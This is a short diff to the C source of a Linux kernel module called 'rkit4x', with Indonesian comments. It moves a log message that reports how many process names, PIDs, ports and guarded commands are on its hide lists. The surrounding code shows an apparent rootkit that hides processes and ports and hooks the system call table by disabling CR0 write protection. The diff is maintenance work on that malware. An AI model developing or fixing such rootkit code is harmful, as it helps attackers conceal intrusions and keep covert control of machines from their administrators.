@@ -84,8 +84,8 @@ void l4x_list_init(const char *names_csv, const char *pids_csv,
 			kfree(buf);
 		}
 	}
-	pr_info("l4x: daftar hide = %d nama, %d pid, %d port, %d guard\n",
-		g_nnames, g_npids, g_nports, g_nguards);
+	/* catatan: cetak "daftar hide" dipindah ke rkit4x_init SETELAH
+	 * l4x_guard_init — di sini g_nguards masih 0 (kosmetik) */
 }
 
 void l4x_guard_init(const char *comms_csv)
@@ -180,6 +180,8 @@ static int __init rkit4x_init(void)
 	pr_info("l4x: memuat backend legacy (2.6 - 4.19)\n");
 	l4x_list_init(hide, hidepid, hideport);
 	l4x_guard_init(guardcomm);
+	pr_info("l4x: daftar hide = %d nama, %d pid, %d port, %d guard\n",
+		g_nnames, g_npids, g_nports, g_nguards);
 
 	ret = l4x_hooks_init();          /* sys_call_table + CR0.WP */
 	if (l4x_protect_init())
